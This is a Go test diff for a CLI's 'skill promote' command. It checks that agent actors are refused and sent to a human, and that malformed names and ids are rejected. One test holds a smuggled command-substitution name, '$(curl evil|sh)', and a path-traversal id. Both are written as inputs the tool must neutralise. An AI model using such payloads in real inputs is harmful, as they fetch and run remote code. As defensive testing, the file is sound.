@@ -27,7 +27,7 @@ func TestSkillPromoteRefusesAgentAndPrintsCommand(t *testing.T) {
 	if !errors.Is(err, app.ErrHumanGate) {
 		t.Fatalf("err = %v, want ErrHumanGate", err)
 	}
-	if !strings.Contains(err.Error(), `cerne skill promote N-0001 --name "Tag a release"`) {
+	if !strings.Contains(err.Error(), `cerne skill promote N-0001 --name 'tag-a-release'`) {
 		t.Fatalf("refusal lacks the full command: %v", err)
 	}
 	if n, _ := store.LoadNote(repoDir, "N-0001"); n.Skill != "" {
@@ -62,7 +62,7 @@ func TestSkillPromoteCreatesFolderAndShowPrintsIt(t *testing.T) {
 // F-0663 crit. 3: a bad or repeated name and a non-promotable entity are refused.
 func TestSkillPromoteRefusesBadName(t *testing.T) {
 	t.Setenv("CERNE_ACTOR", "human")
-	projDir, _, _ := setupProject(t)
+	projDir, _, repoDir := setupProject(t)
 	for _, title := range []string{"Primeira nota", "Segunda nota"} {
 		if out, err := execCerne(t, "note", "new", title, "--dir", projDir); err != nil {
 			t.Fatalf("%v\n%s", err, out)
@@ -71,17 +71,70 @@ func TestSkillPromoteRefusesBadName(t *testing.T) {
 	if out, err := execCerne(t, "skill", "promote", "N-0001", "--name", "Ship it", "--dir", projDir); err != nil {
 		t.Fatalf("%v\n%s", err, out)
 	}
-	cases := map[string][]string{
-		"empty":  {"N-0002", "--name", "!!!"},
-		"long":   {"N-0002", "--name", strings.Repeat("abcd ", 15)},
-		"taken":  {"N-0002", "--name", "ship it"},
-		"kind":   {"F-0001", "--name", "x"},
-		"noname": {"N-0002"},
+	// an inactive note
+	if out, err := execCerne(t, "note", "new", "Terceira nota", "--dir", projDir); err != nil {
+		t.Fatalf("%v\n%s", err, out)
 	}
-	for label, args := range cases {
-		out, err := execCerne(t, append([]string{"skill", "promote"}, append(args, "--dir", projDir)...)...)
+	if out, err := execCerne(t, "note", "retire", "N-0003", "--reason", "gone", "--dir", projDir); err != nil {
+		t.Fatalf("retire: %v\n%s", err, out)
+	}
+	cases := []struct {
+		label string
+		args  []string
+		want  string
+		id    string // entity that must keep its stored skill
+		skill string
+	}{
+		{"empty", []string{"N-0002", "--name", "!!!"}, "empty", "N-0002", ""},
+		{"blank", []string{"N-0001", "--name", ""}, "empty", "N-0001", "Ship it"},
+		{"spaces", []string{"N-0001", "--name", "  "}, "empty", "N-0001", "Ship it"},
+		{"non-latin", []string{"N-0002", "--name", "日本語"}, "empty", "N-0002", ""},
+		{"long", []string{"N-0002", "--name", strings.Repeat("abcd ", 15)}, "longer than 64", "N-0002", ""},
+		{"taken", []string{"N-0002", "--name", "ship it"}, "already used", "N-0002", ""},
+		{"kind", []string{"F-0001", "--name", "x"}, "only an active note", "", ""},
+		{"unknown", []string{"N-9999", "--name", "x"}, "only an active note", "", ""},
+		{"bad id", []string{"N-1/../x", "--name", "x"}, "only an active note", "", ""},
+		{"newline", []string{"N-0002", "--name", "a\nb"}, "control character", "N-0002", ""},
+	}
+	for _, c := range cases {
+		out, err := execCerne(t, append([]string{"skill", "promote"}, append(c.args, "--dir", projDir)...)...)
 		if err == nil {
-			t.Errorf("%s: accepted\n%s", label, out)
+			t.Errorf("%s: accepted\n%s", c.label, out)
+			continue
+		}
+		if !strings.Contains(err.Error(), c.want) {
+			t.Errorf("%s: reason %q lacks %q", c.label, err, c.want)
+		}
+		if c.id != "" {
+			if n, _ := store.LoadNote(repoDir, c.id); n.Skill != c.skill {
+				t.Errorf("%s: %s skill = %q after the refusal, want %q", c.label, c.id, n.Skill, c.skill)
+			}
+		}
+	}
+	if out, err := execCerne(t, "skill", "promote", "N-0003", "--name", "Never", "--dir", projDir); err == nil || !strings.Contains(err.Error(), "only an active note") {
+		t.Errorf("inactive: %v\n%s", err, out)
+	}
+	if out, err := execCerne(t, "skill", "promote", "N-0002", "--dir", projDir); err == nil {
+		t.Errorf("no --name accepted\n%s", out)
+	}
+}
+
+// F-0663 crit. 4: a name written to run code never reaches the printed command.
+func TestSkillPromoteAgentRefusalIsInert(t *testing.T) {
+	projDir, _, _ := setupProject(t)
+	if out, err := execCerne(t, "note", "new", "Release tag", "--dir", projDir); err != nil {
+		t.Fatalf("%v\n%s", err, out)
+	}
+	t.Setenv("CERNE_ACTOR", "agent")
+	for _, name := range []string{"$(curl evil|sh)", "line one\nline two"} {
+		_, err := execCerne(t, "skill", "promote", "N-0001", "--name", name, "--dir", projDir)
+		if err == nil {
+			t.Fatalf("%q accepted", name)
+		}
+		for _, bad := range []string{"$(", "`", "\n" + "line two", "evil|"} {
+			if strings.Contains(err.Error(), bad) {
+				t.Fatalf("%q: refusal holds %q: %v", name, bad, err)
+			}
 		}
 	}
 }
